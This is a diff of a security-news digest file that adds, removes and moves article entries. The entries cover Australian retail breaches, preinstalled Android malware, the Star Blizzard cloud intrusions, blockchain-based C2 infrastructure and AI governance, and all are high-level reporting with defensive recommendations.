-### [Australian minister likens cyberattacks to wildfires: manageable but inevitable](https://www.theregister.com/security/2026/12/10/australian-minister-likens-cyberattacks-to-wildfires-manageable-but-inevitable/5315760)
-2026-12-10 · The Register Security · Palo Alto Networks
-Evidence: press · single source · full text
-
-> On Tuesday, the company took down its e-commerce services to contain damage inflicted by attackers
-
-The situation at retail giant Woolworths has gone from scary to farcical. Woolworths holds around 40 percent of Australia’s grocery market and last Friday suspended its loyalty program after detecting an unauthorized intrusion. On Tuesday, the company took down its e-commerce services to contain damage inflicted by attackers. Behind the scenes, the chain is reportedly trying to restore access to some of its back office applications and has resorted to manual operations in some distribution centers and warehouses. When Woolworths closed its e-commerce operations, its delivery partner DoorDash quickly informed customers it could still arrange deliveries from the supermarket chain. But DoorDash didn’t proactively disclose that it, too, suffered a data breach. The company meekly posted news of that incident on December 4 but didn’t email users. On December 9, however, it sent an email with the subject line “Keep shopping Woolies with DoorDash.” Breach reporting service Have I Been Pwned (HIBP) posted details of the breach on December 7 and emailed subscribers on the 9th, delivering the melancholy news that 273.9 million people may have had their data lifted by a group that calls itself “The Cabal” and shared a sample containing email addresses, names, phone numbers and physical addresses. That’s the same data Woolworths leaked! In the days after the Woolworths incident, Australia experienced a spate of other incidents. Postal service Australia Post leaked five million customers’ PII and was slow to inform regulators or its sole shareholder – Australia’s government. Fertility clinic Monash IVF also leaked “health and treatment information” belonging to at least 53 clients. National Australia bank was whacked by a DDoS attack that impaired its online banking service and apps. Big box store 4WD Supacentre leaked credit card numbers. Megaport saw a handful of its bare metal servers invaded. Cybersecurity and Home Affairs Minister Tony Burke has asked Australians not to panic buy food and suggested that cyberattacks are now like wildfires – disasters that careful management can sometimes prevent or ameliorate, but which Australians must expect are now part of the landscape. Australia’s Signals Directorate has convened a meeting it expects hundreds of major corporations and financial institutions will attend to get its advice on coping with conventional cyberattacks and post-quantum security. Woolworths’ main rival, Coles, has responded to extra demand for its website by queueing would-be visitors. When your correspondent tried to visit its e-commerce facility, that queue was seven minutes long. Just to visit a supermarket web page. ®
 
 ### [Quantum readiness for identity: Find quantum-susceptible credentials, protect the logins you can’t replace yet](https://www.silverfort.com/blog/quantum-readiness-identity-credentials/)
 2026-12-10 · Silverfort Blog
@@ -19151,10 +19701,6 @@ Input Capture: Web Portal Capture (T1056.003)
 
 Kit logs sign-in request bodies, cookies, and token-call replies to .d/ev.jsonl
 
-### [Booz Allen Research Reveals AI-Enabled Attacks Outpace Defensive Capabilities](https://news.google.com/rss/articles/CBMizwFBVV95cUxQYmRJWUNTX0dlU0Z3OWJYVDNRZ2kzZ3VHNnA1VnB5UG5LTFduSnJSS1ZKLTJ5NXQzUERkMWxrLVg2ZFlkVndHNy1kOWViaU4xT3Rrck1MVnhVSlBpMjE1aTB6MnR5M0xRZmZqZzBIMWowM2JOUGhaQUR4M3g2dmU0UmRuYnprMUNQUEs4dExyNzFxczBjOUlxNkhSU3VlMG1hSFZwWnVSRHR1MW5nU2lpQm01RVJKeF9feDZIbFFOTkNyeFRFNGRKQzVCU19DWm8?oc=5)
-2026-12-09 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-Evidence: aggregator · aggregator only · no text
-
 ### [Caspian Raven: Cyber Espionage Targets Central Asia’s Energy and Defense Sectors](https://blog.checkpoint.com/security/caspian-raven-cyber-espionage-targets-central-asias-energy-and-defense-sectors/)
 2026-12-09 · Check Point Blog · Microsoft Security
 Evidence: first-party · 2 sources · full text
@@ -19528,6 +20074,10 @@ Effective PQC posture management in the cloud requires continuous monitoring: sc
 Disclaimer: The data and content written in this blog is based on on open web information available. Analysts and researchers are advised to confirm once again from original sources.
 
 The post Post-Quantum Cryptography in the Cloud: Why Your AWS, Azure, and GCP Environments Need a Quantum-Safe Audit appeared first on Cyble.
+
+### [Booz Allen Research Reveals AI-Enabled Attacks Outpace Defensive Capabilities](https://news.google.com/rss/articles/CBMizwFBVV95cUxQYmRJWUNTX0dlU0Z3OWJYVDNRZ2kzZ3VHNnA1VnB5UG5LTFduSnJSS1ZKLTJ5NXQzUERkMWxrLVg2ZFlkVndHNy1kOWViaU4xT3Rrck1MVnhVSlBpMjE1aTB6MnR5M0xRZmZqZzBIMWowM2JOUGhaQUR4M3g2dmU0UmRuYnprMUNQUEs4dExyNzFxczBjOUlxNkhSU3VlMG1hSFZwWnVSRHR1MW5nU2lpQm01RVJKeF9feDZIbFFOTkNyeFRFNGRKQzVCU19DWm8?oc=5)
+2026-12-09 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+Evidence: aggregator · aggregator only · no text
 
 ### [43 Deepfake Fraud Statistics for 2027: Fake Faces, Real Fraud | Huntress](https://www.huntress.com/blog/deepfake-fraud-statistics)
 2026-12-09 · Huntress Blog · Huntress
@@ -22483,6 +23033,10 @@ Damon Small, board member at cybersecurity services provider Xcape, praised the 
 
 “Security leaders managing critical infrastructure and logistics platforms must prioritize strict segmentation between major hubs, verify complete eradication of persistence mechanisms before reconnecting production hosts, and maintain tested manual fallback procedures so physical cargo and crane operations remain safe during digital containment,” he added.
 
+### [To Make AI Agents Work in Supply Chains, Start with Decisions](https://news.google.com/rss/articles/CBMiekFVX3lxTE4wb0NHN0dvYVZKbk9QeDFVeVM4SkhvN1JGaExqVEdiX2pveFlDVWF2cmlueC02WGNESnVuSXE2aHNfRFN5b2tOUkxPYUNjT1hpWDZ4ajVndmNVR0lKdUJsZG9UZWlPZFlLVTBVNUZnczMwekZoSDBZNWhn?oc=5)
+2026-12-08 · Google News: BCG Platinion · SentinelOne
+Evidence: aggregator · aggregator only · no text
+
 ### [Weekly Update 533: The LifeStance Breach](https://www.troyhunt.com/weekly-update-533/)
 2026-12-08 · Troy Hunt
 Evidence: press · single source · full text
@@ -24570,10 +25124,6 @@ SEE EVO IN ACTION
 Secure AI adoption at scale with Evo
 
 Get a suite of agent-native security solutions that secure, protect, and govern AI-driven development across three loops: the code artifact, the AI workforce, and the AI applications teams build.
-
-### [India’s 2027 cybersecurity alert: Why bigger budgets may not be enough to stop AI attacks](https://news.google.com/rss/articles/CBMi2gFBVV95cUxOVG5oZGVSRTdteXpwampiMUlQRnFQbm1wU2ZZQ0tMdEIxbXZ4ZzdSMHJHc1V3Z0NscGw5NHhObThvaVgxanRPQU90eEVlTWY5RHIwNUNJX3ZwbXd5Zk96aERJZ1hYSEtFZG5uVFMwV21GeGpQU3A2c2dEaF83bXM0NFdncUEwWHk3emxmT2xCdHlsaHowU1J2Ym01ZFBMaEhad0Z5ZlF4MkdyX0drSE16N0pWOFhVbkgwUGVMVHBjVndITFlHSHEyTGpGMHJjN1pLTHhuRUhCUXVYQQ?oc=5)
-2026-12-07 · Google News: PwC · PwC
-Evidence: aggregator · aggregator only · no text
 
 ### [Age of Entitlement: Securing Entra's access packages](https://securitylabs.datadoghq.com/articles/entra-access-packages-part-3-security/)
 2026-12-07 · Datadog Security Labs · Microsoft Security
@@ -30855,10 +31405,6 @@ My next post takes this a step further and covers a separate workflow that autom
 2026-12-02 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
-### [Accenture, Foxconn confirm breaches after ransomware groups claim attacks](https://news.google.com/rss/articles/CBMiakFVX3lxTFBRbGJIb0MxNGx6VUtUUGFlR1QyY0VIdlE0ejY1NWFWd3lZU2pNa2lzVXJuUFVKRDV0QWtJV2cwVUp6M1hCc1M0VVBNajRpMDBYbm41NVk4ajMtYWNETmlFX0luZ3U4LUFtX2c?oc=5)
-2026-12-02 · Google News: Accenture · Accenture
-Evidence: aggregator · aggregator only · no text
-
 ### [Fake Adobe Update Emails Are Handing Threat Actors Remote Control of Victims’ Computers](https://cofense.com/blog/fake-adobe-update-emails-are-handing-threat-actors-remote-control-of-victims-computers)
 2026-12-02 · Cofense Blog
 Evidence: first-party · single source · full text
@@ -35799,90 +36345,6 @@ Advance-fee scams, where victims pay an upfront fee or deposit for goods or serv
 
 “The financial services sector cannot tackle this threat alone. We need stronger obligations on technology and telecommunications firms so that every sector exploited by fraudsters is held accountable and plays its part in preventing harm.”
 
-### [How to protect against preinstalled Android malware](https://securelist.com/tr/how-to-protect-against-preinstalled-android-malware/122093/)
-2026-11-25 · Securelist (Kaspersky) · Kaspersky
-Evidence: first-party · single source · full text
-
-> The latest Triada versions have two key distinguishing features: the ability to inject malicious functionality into any app on the device, system or user-installed, and a...
-
-Introduction
-
-Preinstalled malware on mobile devices is a major threat to user security and privacy. When we buy a new smartphone or tablet, we expect it to be ready to use and secure right out of the box. In some cases, however, devices ship with malware already on them. Such malware can do almost anything: display ads, collect personal data and credentials, track user activity, and more. Preinstalled malware can also turn the infected device into a tool for fraud, such as stealing credit card numbers or other sensitive information, causing financial loss and reputational damage.
-
-We’ve previously reported cases where users bought smartphones on marketplaces with malware already preinstalled. Over the past few months, however, several large organizations have encountered malware embedded in the firmware of mobile devices. The specific risks to corporate security depend on how the devices are used and on the company’s line of business. But because the Trojan sits in the device firmware, any app can be compromised, and the potential damage is hard to overstate. This post looks at the current landscape of preinstalled threats on mobile devices, the risks they pose to corporate users, and available countermeasures, including Kaspersky solutions.
-
-Landscape of preinstalled threats
-
-The total number of devices with malicious code found in their firmware or system apps keeps growing. According to Kaspersky Security Network, the number of such devices detected each month has increased more than 2.5-fold over the past year.
-
-Monthly number of Android devices with preinstalled malware detected by Kaspersky solutions, November 2025 — October 2026 (download)
-
-Several malware families are known to spread through firmware and system apps, the most common being Keenadu and Triada. According to our data, one or another of these two families was found on 88% of infected devices in the first ten months of 2026.
-
-The Triada backdoor (Backdoor.AndroidOS.Triada) was discovered ten years ago and has remained popular with attackers ever since. Early versions of the malware actively exploited Android vulnerabilities to gain root access and the privileges they needed. At that time, Triada was often distributed as a regular app. Over time, however, Android introduced tighter restrictions, and attackers now mostly use the preinstalled version of this backdoor. Throughout 2026, users encountered about twenty markedly distinct variants. The most common ones were Backdoor.AndroidOS.Triada.ag and Backdoor.AndroidOS.Triada.z. The latest Triada versions have two key distinguishing features: the ability to inject malicious functionality into any app on the device, system or user-installed, and a modular architecture that lets attackers tailor the malware to their current targets with additional payloads. Known modules can steal credentials for messaging and social media apps, intercept calls and text messages, replace links in browsers, siphon off cryptocurrency, and run a reverse proxy on the infected device. It’s worth stressing that by loading additional modules, attackers get virtually unlimited capabilities.
-
-Keenadu is another preinstalled backdoor we discovered, which appeared relatively recently. The earliest known firmware version that contains this malware dates back to 2023. Even so, the number of devices infected with Keenadu is considerable: according to our data, more than 220,000 devices were infected in the first ten months of 2026.
-
-Keenadu is similar to Triada in many ways, especially in its main architectural feature: once it’s on a device, attackers can download additional modules with any functionality and inject them into target apps. In most known Keenadu attacks, the malware was used for ad fraud, in particular to generate fake clicks. Technically, however, it can perform any action on the infected device. Notably, on first contact with the C2 servers, the backdoor versions we analyzed received a command to activate after about two and a half months. Until then, the malware showed no activity. This is probably meant to give the device owner time to install all the apps they need and settle into daily use, and to make the compromise harder to detect.
-
-Other families of preinstalled malware exist, although they’re less common than Triada and Keenadu. They include Dwphon, Vo1d, and BADBOX. Their functionality is generally similar: mostly ad fraud and traffic redirection. Note that most cases involve phones and tablets, but preinstalled backdoors also threaten other types of devices. For example, Dwphon has turned up in the firmware of children’s smartwatches, and Vo1d samples in TV box firmware.
-
-Corporate environment
-
-We first saw an organization, rather than a home user, encounter preinstalled malware several years ago. That case involved the Dwphon malware. Over the past year, however, we’ve received more and more reports from different customers. In less than a year, several large organizations have come to us with the same request. After installing Kaspersky Endpoint Security for Android on brand-new, out-of-the-box devices, they saw detections of Keenadu or Triada and asked us to confirm that those detections were genuine.
-
-Note that when we talk about corporate threats, we mean the Corporate Owned, Business Only (COBO) and Corporate Owned, Personally Enabled (COPE) usage scenarios, where the employee’s device belongs to the organization. The difference between these models is that COBO doesn’t allow personal use of the device (and usually blocks it at the software level). With COPE, the organization controls global settings but allows free personal use and, in some cases, even installation of third-party apps. By corporate environment, we mean primarily the setup with centralized procurement, where an organization buys all the devices it needs (hundreds, thousands, or even tens of thousands) for uniform use. This post doesn’t cover infections under the Bring Your Own Device (BYOD) model, where employees use infected personal devices they bought themselves to access company resources or for work communications.
-
-Preinstalled malware appears on a new device as a result of a supply chain attack. Devices can be manufactured and flashed in different places. Likewise, different parties in the production process can create the firmware and prepare it for the device. Malicious code typically gets onto a device in one of three ways:
-
-The manufacturer installs the malware deliberately: the attackers control the entire production process and either sell infected devices cheaply under an obscure brand name or, conversely, pose as a well-known manufacturer, damaging that company’s reputation.
-
-A legitimate brand that makes the final device receives malicious firmware from a contractor acting in bad faith.
-
-A legitimate manufacturer builds the firmware in-house, but the build relies on an already infected base or code component. Here, no one directly involved in manufacturing knows the production chain has been compromised.
-
-What risks do corporate customers face when they buy such devices? Based on the technical capabilities of preinstalled malware, we can identify the following main risks:
-
-Degraded performance of infected devices: shorter battery life, overheating, and glitches in various apps. Some devices have even been known to play random sounds on their own.
-
-Ads on devices, both visible to the user and hidden. They consume extra traffic and also connect the device to various websites, which creates a separate group of risks.
-
-Account takeover in messaging apps, social media, and corporate resources: theft of credentials can damage the company’s reputation and lead to financial losses or even new attacks.
-
-Direct financial losses, such as cryptocurrency theft.
-
-Theft of confidential data and secrets: in effect, spying on corporate devices.
-
-Use in a proxy botnet: the organization’s infected devices can relay arbitrary traffic to any internet resources.
-
-Use in a DDoS botnet: infected devices can be enlisted to launch DDoS attacks on any target. Reputational risks come into play here as well.
-
-External access to the corporate infrastructure through a proxy module. Infected devices are known to have been used as residential proxies to infect other devices on the same local network.
-
-Device downtime: attackers who disable corporate devices in active use can disrupt operations.
-
-Note that not all of the attack scenarios involving preinstalled malware listed above have been seen in real-world incidents. However, Triada and BADBOX, for example, have already expanded their functionality: besides displaying ads, they now steal accounts. We can therefore expect preinstalled malware to keep gaining capabilities that pose even higher risks.
-
-Using Kaspersky solutions to mitigate risks
-
-Mobile Device Management (MDM) is a separate category of solutions built to manage mobile devices, and it helps mitigate infection risks in corporate environments. With MDM, IT teams can centrally configure smartphones, tablets and laptops, enforce security policies, and control app installation. This significantly reduces the risk of infection caused by user actions, because it prevents a user from installing an APK from an attacker’s message, a malicious website, or a rogue app store listing.
-
-However, these measures alone are not effective against preinstalled Trojans. Centralized mobile device management alone is not enough to contain threats like Triada and Keenadu. It must be complemented by protection that can detect malware, including any already present on a device before the company starts using it. The best approach is to combine management and protection in a single agent with a unified console, which simplifies rollout and day-to-day operation: IT teams only need to deploy and maintain one application instead of two.
-
-Kaspersky Next product line, starting with Kaspersky Next EDR Optimum, combines Advanced MDM functionality with antivirus protection. The antivirus engine scans files and installed apps and provides real-time protection. Kaspersky Next can detect malware on Android devices, even in preinstalled apps, and alert administrators to any threats it finds. This allows spotting an infection on a device that nominally complies with corporate policies.
-
-Triada detection report in the unified KSC console (screenshot in Russian)
-
-Note that it’s technically impossible for either antivirus tools or the OS itself to remove preinstalled malware from the system partition. However, Kaspersky Next lowers the risk of buying a whole batch of devices and then finding a preinstalled Trojan that is hard or impossible to remove by reflashing. If Kaspersky Next detects malware like Triada or Keenadu, it alerts the IT administrator, who can then contain the threat by blocking the device’s internet access, clearing app data, rotating passwords, or locking the device entirely. Administrators can monitor and manage the infected device from the unified console of the Kaspersky Security Center.
-
-Threat monitoring in the unified KSC console
-
-Companies planning a mobile infrastructure should account for the risk of encountering preinstalled malware. Before ordering a large batch of devices, we recommend inspecting and pilot-testing sample units. We should stress that this measure is no substitute for installing security software on every device used in the organization. Even if the tests come out fine, an unscrupulous supplier may have deliberately sent clean units for inspection. Protection must also be continuous because, for example, the device update system could come under attack.
-
-Manufacturers need to check devices and firmware code for malware just as customers do. Whether the firmware is written in-house or by a contractor, the result can contain malicious code, as we noted earlier. To detect preinstalled threats, you need a file scanning solution that can respond quickly when it finds malware. Kaspersky Scan Engine is one of the Kaspersky products designed for this task. The engine uses the latest detection technologies to identify a wide range of cyberthreats, including preinstalled ones. It integrates easily into a variety of workflows. For example, it can connect to a software build pipeline or any other system that needs to check files for malicious code.
-
-Triada detection in Kaspersky Scan Engine
-
 ### [9Questions — Michael Crean, SonicWall — How freaked out should PE and portcos be about cyberattacks?](https://news.google.com/rss/articles/CBMifkFVX3lxTE9oNzdlQU9qRDFZbDFSM1Z4WE5GRHFjdzdid1gxeTVQNER4cE5PNHZmMUlnNU1DeWxGalBpY0tMbVUwanpHWlhKbFpRQWZoZWJtTmlTVEdwU2ZQdlpvUjZWV2FHekhaby1VdTREWXZBOHE2Wjd6ZnozdHdKdEMwdw?oc=5)
 2026-11-25 · Google News: SonicWall · SonicWall
 Evidence: aggregator · aggregator only · no text
@@ -37507,6 +37969,10 @@ Will we know when that code changes? Can you see changes to a tool that runs on 
 
 ### [Report: Deloitte finds manufacturing expanded in 2026 despite supply chain uncertainties](https://news.google.com/rss/articles/CBMi3gFBVV95cUxNWmI0b3QxYjZlMGtXRWRQTGdHR1lLT29FNkE5UHNzRVVWbTMydVhyaDdjSXdXMllLaTI4VG1rRGJqWVpjNm9kalhHdVpzWlVpbHcxTUNlZFY2NnF0aXRnc0pWQ2NWOWFaY2lpNVhvTmxPNWlocEJsVHJZamxWV2N4RGpwS3NoaWJJUjBfTTFuTUFKaEpyaFgwbXQ3eDlBT3pFb0hfel90aVBMOGhOLXgxM1hsdzZOd2Y0bUxGNFN2WmpBREZLbHFZbW5FOWdDalZZcTV5ejdQT2VSbDVZenc?oc=5)
 2026-11-24 · Google News: Deloitte · Secureworks
+Evidence: aggregator · aggregator only · no text
+
+### [Hackers claim major research firm, leaking Roblox and KPMG details](https://news.google.com/rss/articles/CBMieEFVX3lxTFBBNWxIb2FZX3Npd3o1a3RkYVNoQXo5RXYwSWxPWXhPemNsdjhmMDRuUmRBQTFLMmY1d0ZKQnRlaVhoWXB6aHpmTzJ5YjljaEZwUTJhWm5TMzR4OGI2NjhGOHZMS0lKaTAzZGVDaGhEODMyNjh3NHdDMA?oc=5)
+2026-11-24 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
 ### [The Next Cyberattack Won’t Wait. Are You Ready?](https://cofense.com/blog/the-next-cyberattack-won-t-wait-are-you-ready)
@@ -42705,32 +43171,6 @@ The tools may keep changing, but the goal for defenders remains the same: detect
 
 The post Same Attacks, New Speed: The Rise of Agentic Offensive Frameworks appeared first on Cato Networks.
 
-### [LABScon26 Replay | Governing Just-in-Time Intelligence: AI, Dual-Use Capabilities, and the Limits of Guardrails](https://www.sentinelone.com/labs/labscon26-replay-governing-just-in-time-intelligence-ai-dual-use-capabilities-and-the-limits-of-guardrails/)
-2026-11-18 · SentinelLabs · SentinelOne
-Evidence: first-party · single source · full text
-
-> For policymakers, AI providers and threat researchers, this talk offers a historical lens on how offensive capability spreads and a starting point for thinking about how to...
-
-In his LABScon 26 talk, Mauro Vignati, Advisor on Digital Technologies of Warfare at the International Committee of the Red Cross (ICRC), argues that guardrails cannot address the deeper problem with frontier AI. Advanced cognitive capabilities are now distributed through the same on-demand, as-a-service model that has shaped industry, and later cybercrime, for seventy years. That model was designed for industrial efficiency, not for technology this powerful.
-
-Vignati traces the model back to Toyota’s post-war just-in-time production system, built on the principle that customers get only what they need and pay only for what they get. The IT needed to coordinate that system helped give rise to application service providers and eventually to software-as-a-service. Cybercriminals later adopted the same logic for crimeware and ransomware, and hacktivists for DDoS campaigns. In each case the people taking part needed no technical skill of their own.
-
-Model-as-a-service differs from its predecessors because the capability is dual-use at the source, supplied by private technology firms largely independent of who the end users are or what they intend. Vignati explains why criminals who tried to build their own AI systems have largely turned to wrapping commercial ones instead, leaving the legitimate economy to carry the cost of training and infrastructure. He then draws on cybernetics’ law of requisite variety, the principle that any system regulating another must match its complexity, to argue that AI governance has no simple fix. In its place he proposes a layered framework for deciding what a model can do, for whom and under what conditions.
-
-His warning is that as long as the industry keeps offering powerful general-purpose models, criminals and activists will continue to parasitise commercial services.
-
-For policymakers, AI providers and threat researchers, this talk offers a historical lens on how offensive capability spreads and a starting point for thinking about how to govern it.
-
-About the Author
-
-Mauro Vignati is Advisor on Digital Technologies of Warfare at the International Committee of the Red Cross (ICRC). His work focuses on the militarisation of digital space and AI, the exploitation of the cognitive domain as a means of confrontation, and the impact of digital technologies in armed conflict on civilians, critical infrastructure and society. He has more than 20 years of experience in cybersecurity and previously spoke at LABScon 2022.
-
-About LABScon
-
-This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
-
-Keep up with all the latest on LABScon here.
-
 ### [Suspected Chinese APT Rebuilds EggStreme Malware After Exposure](https://www.infosecurity-magazine.com/news/eggstreme-malware-rebuilt-after/)
 2026-11-18 · Infosecurity Magazine
 Evidence: press · 3 sources · full text
@@ -42767,971 +43207,31 @@ Bitdefender's recommendations included restricting built-in Windows tools an env
 
 The company argued that exposure could cost operators more than one campaign, since tooling is often shared. It said that raised a question about handing such operations to autonomous AI tools, where the chance of discovery was high, though its data did not test it.
 
-### [Russian Espionage Actor Star Blizzard Focuses on Cloud Identities for Mass Data Theft](https://www.infosecurity-magazine.com/news/russian-star-blizzard-cloud-data/)
-2026-11-18 · Infosecurity Magazine · SentinelOne
-Evidence: press · single source · full text
-
-> The latest analysis, based on two recent intrusions at US-based organizations, provides new details into the group’s social engineering and post-compromise tradecraft, which...
-
-New analysis from Google has revealed how Russian cyber-espionage group Star Blizzard is using sophisticated social engineering techniques and cloud account compromises to collect intelligence from targets across North America and Europe.
-
-The group, also known as Coldriver, Callisto, Cold Relic and Gossamer Bear, is known for its use of spearphishing techniques to steal credentials from high-value targets in sectors related to policy making and defense.
-
-Once Cold Relic compromises a target, it uses stolen emails and data to establish authentic pretexts and impersonate contacts when reaching out to subsequent targets.
-
-The latest analysis, based on two recent intrusions at US-based organizations, provides new details into the group’s social engineering and post-compromise tradecraft, which includes a growing focus on cloud compromise for data collection and to help facilitate attacks on other organizations.
-
-“Cold Relic’s campaigns demonstrate the convergence of human-centric social engineering and cloud identity abuse. By obtaining access to strategic personnel rosters and operational documents, Russian intelligence services turn legitimate business communications into attack vectors against trusted partners,” Google wrote in a blog dated November 17, 2026.
-
-“Their ability to navigate across multiple cloud ecosystems highlights that organizations must defend their entire identity estate holistically,” the researchers added.
-
-Google has also observed evidence of new phishing operations by the threat actor as recently as November 2026, showing that the group remains an active threat.
-
-Read now: Microsoft and US Government Disrupt Russian Star Blizzard Operations
-
-The Latest Cold Relic Techniques
-
-The first intrusion tracked by Google took place in late 2025, when Star Blizzard compromised the cloud productivity environment of a US-based organization.
-
-The threat actor leveraged a residential proxy network in the US located in close geographical proximity to the victim. It used the stolen credentials of a super admin account in combination with a multi-factor authentication (MFA) push notification fatigue attack to gain access.
-
-After the victim user accepted an MFA request, Star Blizzard used its super admin privileges to download the contents of the entire organization’s cloud storage drive by both mass sharing files to an attacker-operated email account and downloading files directly.
-
-It also exported full employee lists and initiated a domain-wide data export via Google Workspace Customer Takeout via the stolen credentials.
-
-Additionally, the actor took steps to remove forensic evidence of its activity, including deleting Alert Center notifications.
-
-Following this activity, Star Blizzard was found to have maintained access to the victim’s environment for several months, continuing to target cloud drive document access related to credentials, email archives, personnel information and other documents related to its intelligence collection aims.
-
-When the actor was removed from the victim’s environment, Google said it observed email accounts used to impersonate employees from the victim organizations to target individuals in the same professional circles.
-
-The second intrusion tracked by the Google researchers arose from Star Blizzard impersonating an employee from the first compromise. The actor initiated communications over a secure messaging app, ultimately sharing phishing links during the course of the conversation.
-
-These links successfully provided the actor with credentials and authentication tokens for Entra ID, which was used by the second victim as its federated single sign-on provider (SSO) for Google Workspace.
-
-Upon successful authentication, Star Blizzard registered and used a new MFA device in the SSO solution to retain access to the user account throughout the intrusion.
-
-As in the first case, the group performed bulk download of files accessible in the compromised user’s cloud drive.
-
-Google’s analysis of the two incidents noted that in addition to the mass collection of files and email archives, Star Blizzard undertakes searches for data that can support subsequent spear-phishing operations, including organizational rosters, contact lists, resumes, and event schedules to build convincing pretexts for future targets.
-
-Organizations Urged to Harden Systems Against Cold Relic Activity
-
-Google set out a range of recommendations for security teams to mitigate the updated tactics deployed by Star Blizzard. These include:
-
-Given Cold Relic’s use of residential proxy networks, organizations should enrich authentication logs with residential proxy and VPN IP reputation feeds and apply conditional access policies to block or detect logons from known proxy networks
-
-Implement cloud storage data loss prevention (DLP) policies to warn or block users attempting to create, upload, or externally share files matching sensitive patterns. This is because Cold Relic’s intrusions were helped by users storing credentials and other secrets within their organization’s cloud storage platforms
-
-If an intrusion is identified, revoke all user sessions and force password resets for impacted accounts
-
-Enforce phishing-resistant MFA, particularly hardware keys which cannot be intercepted or approved via fatigue attacks
-
-Restrict and audit passkey registrations
-
-### [The challenge of defending against bulletproof dead drops on public blockchains](https://blog.talosintelligence.com/the-challenge-of-defending-against-bulletproof-dead-drops-on-public-blockchains/)
-2026-11-18 · Talos Intelligence · Cisco Security
+### [LABScon26 Replay | Governing Just-in-Time Intelligence: AI, Dual-Use Capabilities, and the Limits of Guardrails](https://www.sentinelone.com/labs/labscon26-replay-governing-just-in-time-intelligence-ai-dual-use-capabilities-and-the-limits-of-guardrails/)
+2026-11-18 · SentinelLabs · SentinelOne
 Evidence: first-party · single source · full text
 
-> By redirecting malware traffic to researcher-controlled servers, researchers can not only disrupt the botnet but map the full victim community, gather forensic telemetry, and...
+> For policymakers, AI providers and threat researchers, this talk offers a historical lens on how offensive capability spreads and a starting point for thinking about how to...
 
-The evolution of malware command-and-control (C2) infrastructure has shifted away from fragile, centralized servers and hardcoded domains toward resilient, decentralized blockchain networks that eliminate single points of failure.
+In his LABScon 26 talk, Mauro Vignati, Advisor on Digital Technologies of Warfare at the International Committee of the Red Cross (ICRC), argues that guardrails cannot address the deeper problem with frontier AI. Advanced cognitive capabilities are now distributed through the same on-demand, as-a-service model that has shaped industry, and later cybercrime, for seventy years. That model was designed for industrial efficiency, not for technology this powerful.
 
-Threat actors are leveraging immutable public ledgers such as Bitcoin transactions, EVM smart contracts via techniques like EtherHiding, TRON wallets, and Solana memo programs to store, mask, and persistently update their operational endpoints.
+Vignati traces the model back to Toyota’s post-war just-in-time production system, built on the principle that customers get only what they need and pay only for what they get. The IT needed to coordinate that system helped give rise to application service providers and eventually to software-as-a-service. Cybercriminals later adopted the same logic for crimeware and ransomware, and hacktivists for DDoS campaigns. In each case the people taking part needed no technical skill of their own.
 
-By executing read-only remote procedure call (RPC) queries to retrieve encrypted C2 configurations directly into compromised endpoint memory, adversaries can continuously bypass traditional perimeter defenses and domain seizures.
+Model-as-a-service differs from its predecessors because the capability is dual-use at the source, supplied by private technology firms largely independent of who the end users are or what they intend. Vignati explains why criminals who tried to build their own AI systems have largely turned to wrapping commercial ones instead, leaving the legitimate economy to carry the cost of training and infrastructure. He then draws on cybernetics’ law of requisite variety, the principle that any system regulating another must match its complexity, to argue that AI governance has no simple fix. In its place he proposes a layered framework for deciding what a model can do, for whom and under what conditions.
 
-Modern cybersecurity requires a fundamental shift away from static domain blocklists toward monitoring anomalous outbound JSON-RPC traffic, analyzing endpoint memory, and treating blockchain infrastructure as an active threat communication channel.
+His warning is that as long as the industry keeps offering powerful general-purpose models, criminals and activists will continue to parasitise commercial services.
 
-The command-and-control (C2) channel is the operational backbone of any persistent malware campaign. It is also the most fragile component. The moment an actor's C2 infrastructure is identified and reported to the hosting provider, the domain registrar, or law enforcement, the campaign's operational capability collapses. This fundamental asymmetry, where defenders need to identify only a single infrastructure link to disrupt an operation, has driven a multi-decade arms race in resilience techniques, spanning from fast flux DNS evasion to decentralized and peer-to-peer architectures.
+For policymakers, AI providers and threat researchers, this talk offers a historical lens on how offensive capability spreads and a starting point for thinking about how to govern it.
 
-Traditional C2 infrastructure where malware beacons to a hardcoded domain or IP address is volatile by design. Security researchers or incident responders who identify the C2 address can trigger a response. The hosting provider can null-route the IP addresses and the domain registrars can suspend malicious domains under abuse policies, law enforcement can obtain court orders compelling infrastructure seizure, and threat intelligence vendors push blocklist updates that cut off the malware from its C2 links across several compromised endpoints simultaneously.
+About the Author
 
-This single point of failure model renders sophisticated malware families inactive once their C2 is identified and sinkholed. By redirecting malware traffic to researcher-controlled servers, researchers can not only disrupt the botnet but map the full victim community, gather forensic telemetry, and notify affected organizations.
+Mauro Vignati is Advisor on Digital Technologies of Warfare at the International Committee of the Red Cross (ICRC). His work focuses on the militarisation of digital space and AI, the exploitation of the cognitive domain as a means of confrontation, and the impact of digital technologies in armed conflict on civilians, critical infrastructure and society. He has more than 20 years of experience in cybersecurity and previously spoke at LABScon 2022.
 
-The arms race
+About LABScon
 
-Threat actors have progressively hardened their C2 infrastructure through several evasion techniques to outpace defensive capabilities. Amongst these techniques, some of the popular approaches include the employment of domain generation algorithms (DGA), content delivery network (CDN) domain fronting, peer-to-peer (P2P) architecture, and dead drop resolvers.
+This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
 
-DGAs replace static, hardcoded server domains with dynamically generated domains. Malware programmed with a shared mathematical seed computes hundreds or thousands of pseudorandom domain names on a scheduled basis, systematically attempting to resolve each one until it establishes contact with an address registered by the threat actor. While this technique prevents defenders from neutralizing an entire operation by simply seizing or blocklisting a single domain, defenders counteracted DGAs by reverse engineering the generation algorithms, predicting future domains for proactive sinkholing, and applying machine learning models to detect algorithmically generated strings within enterprise DNS queries.
-
